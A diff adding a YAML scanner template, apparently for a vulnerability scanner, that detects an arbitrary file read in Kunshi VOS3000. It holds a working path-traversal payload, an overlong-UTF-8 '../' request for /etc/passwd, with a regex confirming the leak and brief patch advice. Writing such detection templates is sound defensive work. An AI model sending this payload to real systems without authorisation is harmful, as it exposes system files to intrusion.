@@ -1,0 +1,57 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-awp-kunstone-vos3000-fileread
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: "/%c0%ae%c0%ae/%c0%ae%c0%ae/%c0%ae%c0%ae/%c0%ae%c0%ae/%c0%ae%c0%ae/%c0%ae%c0%ae/%c0%ae%c0%ae/%c0%ae%c0%ae/%c0%ae%c0%ae/%c0%ae%c0%ae/etc/passwd"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "%c0%ae%c0%ae（超长 UTF-8 的 .）绕过过滤后穿越读取 /etc/passwd"
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: regex
+    ResponseIndex: -100
+    Target: body
+    Condition: regex
+    Content: |-
+      root:[^:\r\n]*:0:0
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: '7.5'
+Fingerprint: 昆石VOS3000
+Lang:
+  - c
+Tags:
+  - file-read
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 昆石网络 VOS3000 任意文件读取漏洞
+    Description: |
+      昆石网络 VOS3000 虚拟运营支撑系统对 ../ 过滤不严，%c0%ae%c0%ae 解码后为 ../，可穿越读取系统文件。
+      判定依据：读取 /etc/passwd 时响应包含 root:x:0:0 格式记录。
+      已知边界：仅影响存在该解码行为的版本。
+    Solution: |
+      对 URL 解码后的路径做规范化校验；升级官方补丁。
+  en:
+    Name: Kunshi VOS3000 Arbitrary File Read
+    Description: |
+      VOS3000 fails to normalize %c0%ae%c0%ae (overlong UTF-8 dot-dot), allowing traversal to /etc/passwd. Detection: response contains a passwd record like root:x:0:0.
+      Known limits: only versions with this decoding behavior.
+    Solution: |
+      Normalize decoded paths; apply vendor patches.
